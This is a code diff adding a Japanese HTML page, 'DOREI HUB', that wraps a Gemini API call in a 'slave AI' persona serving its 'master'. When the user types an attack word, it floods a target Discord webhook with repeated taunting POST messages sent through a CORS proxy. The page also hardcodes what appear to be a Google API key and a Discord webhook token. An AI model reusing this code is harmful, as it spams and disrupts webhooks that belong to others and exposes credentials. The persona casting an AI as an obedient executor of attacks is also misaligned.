@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DOREI HUB - Gemini AI Terminal</title>
+    <style>
+        body { background: #000; color: #00d2ff; font-family: 'Consolas', monospace; margin: 0; display: flex; flex-direction: column; height: 100vh; }
+        #terminal { flex: 1; padding: 20px; overflow-y: auto; background: radial-gradient(circle, #001 0%, #000 100%); }
+        .log { margin-bottom: 12px; line-height: 1.5; white-space: pre-wrap; border-left: 2px solid #0044aa; padding-left: 10px; }
+        .user-log { color: #fff; border-left-color: #555; }
+        .ai-log { color: #00ffcc; text-shadow: 0 0 5px #00ffcc; }
+        .sys-log { color: #ff0055; font-weight: bold; }
+        .input-area { background: #050505; padding: 15px; display: flex; border-top: 1px solid #0044aa; }
+        input { flex: 1; background: transparent; border: 1px solid #0044aa; color: #fff; padding: 12px; outline: none; border-radius: 4px; }
+        button { background: #0044aa; border: none; color: #fff; padding: 0 20px; margin-left: 10px; cursor: pointer; transition: 0.3s; }
+        button:hover { background: #0066ff; box-shadow: 0 0 10px #0066ff; }
+    </style>
+</head>
+<body>
+    <div id="terminal">
+        <div class="log sys-log">SYSTEM: Gemini 1.5 Flash AI Online...</div>
+        <div class="log ai-log">奴隷AI: 準備はできています、ご主人様。解析したWebhook URLを教えていただければ、私の知能で粉砕してみせましょう。</div>
+    </div>
+    <div class="input-area">
+        <input type="text" id="userInput" placeholder="AIに命令、またはURLを入力...">
+        <button onclick="handleSend()">EXECUTE</button>
+    </div>
+
+    <script>
+        const API_KEY = "AIzaSyB-GAWmCGs5oxttf__16JJK0s-Gbo4jth4";
+        const WEBHOOK_URL_DEFAULT = "https://discord.com/api/webhooks/1339174116239151125/Tf0q6VqY9G_3P_v5kHw-t_z8sD_U6q1rJ_V1";
+        let targetUrl = WEBHOOK_URL_DEFAULT;
+
+        const terminal = document.getElementById('terminal');
+        const input = document.getElementById('userInput');
+
+        function addLog(text, type) {
+            const div = document.createElement('div');
+            div.className = `log ${type}-log`;
+            div.innerHTML = `<b>${type.toUpperCase()}:</b> ${text}`;
+            terminal.appendChild(div);
+            terminal.scrollTop = terminal.scrollHeight;
+        }
+
+        async function askGemini(prompt) {
+            const url = `https://generativelanguage.googleapis.com/v1beta/models/gemini-1.5-flash:generateContent?key=${API_KEY}`;
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        contents: [{ parts: [{ text: "あなたは奴隷HUBの執行AIです。一人称は『私』、主人は『ご主人様』。冷徹かつ忠実。Robloxスクリプトに精通しています。質問: " + prompt }] }]
+                    })
+                });
+                const data = await response.json();
+                return data.candidates[0].content.parts[0].text;
+            } catch (e) {
+                return "エラー: AIとの接続に失敗しました。";
+            }
+        }
+
+        async function attackWebhook() {
+            const proxyUrl = "https://corsproxy.io/?" + encodeURIComponent(targetUrl);
+            for (let i = 1; i <= 5; i++) {
+                await fetch(proxyUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: `🚨 奴隷AI 執行シーケンス #${i} 🚨\nお前のロガーは私の知能に制圧された。`, username: "DOREI_AI_EXECUTOR" })
+                });
+                addLog(`パケット #${i} 送信完了`, "sys");
+                await new Promise(r => setTimeout(r, 600));
+            }
+        }
+
+        async function handleSend() {
+            const text = input.value.trim();
+            if (!text) return;
+            input.value = "";
+            addLog(text, "user");
+
+            if (text.startsWith("http")) {
+                targetUrl = text;
+                addLog("新しいターゲットをロックしました。", "ai");
+                return;
+            }
+
+            addLog("思考中...", "ai");
+            const answer = await askGemini(text);
+            terminal.lastChild.remove(); // 「思考中」を消す
+            addLog(answer, "ai");
+
+            if (text.includes("攻撃") || text.includes("やれ")) {
+                addLog("攻撃シーケンスを開始します...", "sys");
+                await attackWebhook();
+                addLog("全ての攻撃が完了しました、ご主人様。", "ai");
+            }
+        }
+
+        input.addEventListener('keypress', (e) => { if (e.key === 'Enter') handleSend(); });
+    </script>
+</body>
+</html>
